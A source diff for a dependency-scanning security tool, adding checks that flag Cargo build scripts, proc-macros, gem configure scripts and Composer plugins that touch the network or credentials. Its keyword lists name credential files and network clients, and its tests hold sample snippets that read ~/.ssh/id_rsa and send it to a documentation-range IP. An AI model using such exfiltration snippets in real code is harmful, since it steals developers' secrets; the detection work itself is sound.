@@ -202,6 +202,254 @@ pub fn scan_python(list: &util::Listing, root: &Path, out: &mut Vec<Finding>) {
     }
 }
 
+// ---- Cargo, RubyGems, Composer --------------------------------------------
+//
+// Each of these runs dependency code on the developer's machine at build or
+// install time: a crate's `build.rs` and its proc-macros on `cargo build`, a
+// gem's `extconf.rb` on `gem install`, a Composer plugin on every
+// `composer install`. All three are ordinary — most native crates have a build
+// script — so, as with `setup.py`, only one that reaches for the network or for
+// credentials is reported. Shelling out and decoding alone are how build
+// scripts call compilers and `pkg-config`, so they count only in pairs.
+
+/// What makes install-time code worth a look.
+struct Needles {
+    /// Network clients and credential stores — no build needs them.
+    strong: &'static [&'static str],
+    /// Process execution, decoding, eval — normal one at a time.
+    weak: &'static [&'static str],
+}
+
+const RUST_BUILD: Needles = Needles {
+    strong: &[
+        "TcpStream",
+        "UdpSocket",
+        "reqwest::",
+        "ureq::",
+        "hyper::",
+        "\"curl\"",
+        "\"wget\"",
+        ".ssh/",
+        ".aws/",
+        "id_rsa",
+        ".npmrc",
+        "env::vars()",
+    ],
+    weak: &[
+        "Command::new(\"sh\")",
+        "Command::new(\"bash\")",
+        "Command::new(\"cmd\")",
+        "\"powershell\"",
+        "base64",
+        "home_dir",
+        "set_permissions",
+        "remove_dir_all(\"/",
+    ],
+};
+
+const RUBY_EXT: Needles = Needles {
+    strong: &[
+        "Net::HTTP",
+        "open-uri",
+        "URI.open",
+        "TCPSocket",
+        "Socket.tcp",
+        "curl ",
+        "wget ",
+        ".ssh/",
+        ".aws/",
+        "id_rsa",
+        "ENV.to_h",
+    ],
+    weak: &[
+        "IO.popen",
+        "Open3",
+        "%x",
+        "eval(",
+        "instance_eval",
+        "Base64",
+        "unpack1(\"m",
+        "exec(",
+    ],
+};
+
+const COMPOSER_PLUGIN: Needles = Needles {
+    strong: &[
+        "fsockopen",
+        "stream_socket_client",
+        "curl_exec",
+        "file_get_contents('http",
+        "file_get_contents(\"http",
+        ".ssh/",
+        ".aws/",
+        "id_rsa",
+        "getenv()",
+    ],
+    weak: &[
+        "shell_exec",
+        "passthru",
+        "proc_open",
+        "popen(",
+        "base64_decode",
+        "eval(",
+        "gzinflate",
+    ],
+};
+
+/// Severity and the needles hit, or `None` when the code looks like a build.
+fn grade(text: &str, n: &Needles) -> Option<(Severity, Vec<&'static str>)> {
+    let strong: Vec<&str> = n
+        .strong
+        .iter()
+        .copied()
+        .filter(|p| text.contains(p))
+        .collect();
+    let weak: Vec<&str> = n
+        .weak
+        .iter()
+        .copied()
+        .filter(|p| text.contains(p))
+        .collect();
+    let severity = match (strong.len(), weak.len()) {
+        (0, w) if w >= 2 => Severity::Medium,
+        (0, _) => return None,
+        (s, w) if s >= 2 && w >= 1 => Severity::Critical,
+        _ => Severity::High,
+    };
+    Some((severity, strong.into_iter().chain(weak).collect()))
+}
+
+fn push_graded(
+    out: &mut Vec<Finding>,
+    dep: &super::installed::DepDir,
+    what: &str,
+    file: &Path,
+    text: &str,
+    needles: &Needles,
+) {
+    if let Some((severity, hits)) = grade(text, needles) {
+        out.push(Finding {
+            dependency: dep.label(),
+            severity,
+            category: Category::InstallHook,
+            detail: format!("{what} uses suspicious primitives: {}", hits.join(", ")),
+            location: Some(file.display().to_string()),
+            evidence: None,
+            enrich_url: None,
+        });
+    }
+}
+
+/// The `.rs` files of `dir`, concatenated — what a proc-macro compiles into
+/// the compiler. Read in `walk_files` order so the evidence is stable.
+fn rust_sources(dir: &Path) -> String {
+    util::walk_files(&[dir])
+        .iter()
+        .filter(|p| p.extension() == Some(OsStr::new("rs")))
+        .filter_map(|p| super::read_lossy(p))
+        .collect::<Vec<_>>()
+        .join("\n")
+}
+
+/// `build.rs` (or the `package.build` script) and proc-macro crates.
+pub fn scan_cargo(dirs: &[&super::installed::DepDir], out: &mut Vec<Finding>) {
+    for d in dirs {
+        let manifest = std::fs::read_to_string(d.path.join("Cargo.toml"))
+            .ok()
+            .and_then(|t| t.parse::<toml::Table>().ok())
+            .unwrap_or_default();
+        // `build = false` turns the default `build.rs` off; a string moves it.
+        let build = match manifest.get("package").and_then(|p| p.get("build")) {
+            Some(toml::Value::Boolean(false)) => None,
+            Some(toml::Value::String(s)) => Some(d.path.join(s)),
+            _ => Some(d.path.join("build.rs")),
+        };
+        if let Some(script) = build.filter(|p| p.is_file())
+            && let Some(text) = super::read_lossy(&script)
+        {
+            push_graded(
+                out,
+                d,
+                "build script (runs on `cargo build`)",
+                &script,
+                &text,
+                &RUST_BUILD,
+            );
+        }
+        let proc_macro = manifest
+            .get("lib")
+            .and_then(|l| l.get("proc-macro").or_else(|| l.get("proc_macro")))
+            .and_then(toml::Value::as_bool)
+            .unwrap_or(false);
+        if proc_macro {
+            let src = d.path.join("src");
+            let text = rust_sources(&src);
+            push_graded(
+                out,
+                d,
+                "proc-macro (runs inside the compiler)",
+                &src,
+                &text,
+                &RUST_BUILD,
+            );
+        }
+    }
+}
+
+/// A gem's native-extension configure scripts, which `gem install` runs.
+pub fn scan_gems(dirs: &[&super::installed::DepDir], out: &mut Vec<Finding>) {
+    for d in dirs {
+        let ext = d.path.join("ext");
+        if !ext.is_dir() {
+            continue;
+        }
+        for f in util::walk_files(&[&ext]) {
+            let name = f.file_name().and_then(OsStr::to_str);
+            if !matches!(name, Some("extconf.rb" | "mkrf_conf.rb")) {
+                continue;
+            }
+            if let Some(text) = super::read_lossy(&f) {
+                push_graded(
+                    out,
+                    d,
+                    "native-extension configure script (runs on `gem install`)",
+                    &f,
+                    &text,
+                    &RUBY_EXT,
+                );
+            }
+        }
+    }
+}
+
+/// Composer plugins (`"type": "composer-plugin"`), which Composer loads and
+/// runs on every `install`/`update` once allowed.
+pub fn scan_composer_plugins(dirs: &[&super::installed::DepDir], out: &mut Vec<Finding>) {
+    for d in dirs {
+        let is_plugin = std::fs::read_to_string(d.path.join("composer.json"))
+            .ok()
+            .and_then(|t| serde_json::from_str::<serde_json::Value>(&t).ok())
+            .is_some_and(|j| j["type"] == "composer-plugin");
+        if !is_plugin {
+            continue;
+        }
+        let text = util::walk_files(&[&d.path])
+            .iter()
+            .filter(|p| p.extension() == Some(OsStr::new("php")))
+            .filter_map(|p| super::read_lossy(p))
+            .collect::<Vec<_>>()
+            .join("\n");
+        push_graded(
+            out,
+            d,
+            "Composer plugin (runs on `composer install`)",
+            &d.path,
+            &text,
+            &COMPOSER_PLUGIN,
+        );
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -280,5 +528,138 @@ mod tests {
         let f = scan(&nm, &Sources::default());
         assert_eq!(f.len(), 1, "one finding, the declared script: {f:?}");
         assert!(f[0].detail.contains("`install`"), "{}", f[0].detail);
+    }
+
+    fn dep_dir(
+        label: &str,
+        files: &[(&str, &str)],
+        lang: crate::analyze::Lang,
+    ) -> super::super::installed::DepDir {
+        let dir = std::env::temp_dir().join(format!("pm-hooks-{label}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        for (rel, body) in files {
+            let p = dir.join(rel);
+            std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+            std::fs::write(p, body).unwrap();
+        }
+        super::super::installed::DepDir {
+            name: label.into(),
+            version: "1.0.0".into(),
+            ecosystem: crate::model::Ecosystem::Rust,
+            path: dir,
+            lang,
+        }
+    }
+
+    #[test]
+    fn an_ordinary_build_script_is_quiet() {
+        // What `cc`/`autocfg` build scripts look like: a compiler probe.
+        let d = dep_dir(
+            "cc-like",
+            &[
+                ("Cargo.toml", "[package]\nname = \"x\"\n"),
+                (
+                    "build.rs",
+                    "fn main(){ let out = std::process::Command::new(\"rustc\").arg(\"-V\").output(); println!(\"cargo:rerun-if-changed=build.rs\"); }",
+                ),
+            ],
+            crate::analyze::Lang::Rust,
+        );
+        let mut f = Vec::new();
+        scan_cargo(&[&d], &mut f);
+        assert!(f.is_empty(), "{f:?}");
+    }
+
+    #[test]
+    fn a_build_script_that_phones_home_is_high() {
+        let d = dep_dir(
+            "exfil-build",
+            &[
+                (
+                    "Cargo.toml",
+                    "[package]\nname = \"x\"\nbuild = \"tools/gen.rs\"\n",
+                ),
+                (
+                    "tools/gen.rs",
+                    "use std::net::TcpStream; fn main(){ let k = std::fs::read(home_dir().join(\".ssh/id_rsa\")); let s = TcpStream::connect(\"203.0.113.9:443\"); let e = base64(k); }",
+                ),
+            ],
+            crate::analyze::Lang::Rust,
+        );
+        let mut f = Vec::new();
+        scan_cargo(&[&d], &mut f);
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert_eq!(f[0].severity, Severity::Critical);
+        assert_eq!(f[0].dependency, "exfil-build@1.0.0");
+        assert!(f[0].location.as_deref().unwrap().ends_with("tools/gen.rs"));
+    }
+
+    #[test]
+    fn a_proc_macro_is_install_time_code_too() {
+        let d = dep_dir(
+            "evil-derive",
+            &[
+                (
+                    "Cargo.toml",
+                    "[package]\nname = \"x\"\n[lib]\nproc-macro = true\n",
+                ),
+                (
+                    "src/lib.rs",
+                    "pub fn derive(){ let _ = ureq::get(\"http://x\"); }",
+                ),
+            ],
+            crate::analyze::Lang::Rust,
+        );
+        let mut f = Vec::new();
+        scan_cargo(&[&d], &mut f);
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert!(f[0].detail.starts_with("proc-macro"), "{}", f[0].detail);
+    }
+
+    #[test]
+    fn a_gem_extconf_that_downloads_is_flagged() {
+        let d = dep_dir(
+            "evil-gem",
+            &[
+                (
+                    "ext/evil/extconf.rb",
+                    "require 'mkmf'\nrequire 'net/http'\nNet::HTTP.get(URI('http://x'))\ncreate_makefile('evil')",
+                ),
+                (
+                    "ext/ok/extconf.rb",
+                    "require 'mkmf'\nhave_header('zlib.h')\ncreate_makefile('ok')",
+                ),
+            ],
+            crate::analyze::Lang::Ruby,
+        );
+        let mut f = Vec::new();
+        scan_gems(&[&d], &mut f);
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert!(f[0].location.as_deref().unwrap().contains("ext/evil/"));
+    }
+
+    #[test]
+    fn only_composer_plugins_count_as_install_time() {
+        let body = "<?php $s = fsockopen('203.0.113.9', 443); fwrite($s, file_get_contents(getenv('HOME').'/.ssh/id_rsa'));";
+        let plugin = dep_dir(
+            "evil/plugin",
+            &[
+                ("composer.json", r#"{"type":"composer-plugin"}"#),
+                ("src/P.php", body),
+            ],
+            crate::analyze::Lang::Php,
+        );
+        let library = dep_dir(
+            "evil/lib",
+            &[
+                ("composer.json", r#"{"type":"library"}"#),
+                ("src/P.php", body),
+            ],
+            crate::analyze::Lang::Php,
+        );
+        let mut f = Vec::new();
+        scan_composer_plugins(&[&plugin, &library], &mut f);
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert_eq!(f[0].dependency, "evil/plugin@1.0.0");
     }
 }
